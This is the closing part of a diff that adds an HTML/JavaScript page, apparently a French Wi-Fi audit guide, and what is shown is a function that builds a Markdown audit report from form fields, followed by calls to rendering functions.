+        body.appendChild(tr);
+      });
+    }
+
+    function generateReport() {
+      const md = [
+        "## Fiche de rapport — Audit Wi-Fi",
+        `- **Cible :** ${document.getElementById("r_target").value || "N/A"}`,
+        `- **Méthode et prérequis :** ${document.getElementById("r_method").value || "N/A"}`,
+        `- **Preuves :** ${document.getElementById("r_proof").value || "N/A"}`,
+        `- **Résultat :** ${document.getElementById("r_result").value || "N/A"}`,
+        `- **Limites :** ${document.getElementById("r_limits").value || "N/A"}`,
+        `- **Recommandations :** ${document.getElementById("r_reco").value || "N/A"}`
+      ].join("\n");
+      const wrap = document.getElementById("report_out_wrap");
+      const out = document.getElementById("report_out");
+      wrap.style.display = "block";
+      out.innerHTML = "";
+      out.appendChild(makeCmdBox(md));
+    }
+
+    renderDynamicCommands();
+    renderMethods(0);
+    renderTrouble();
+    evaluateWorkflow();
+  </script>
+</body>
+</html>
+guide_audit_wifi-v2.html
+Affichage de guide_audit_wifi-v2.html.
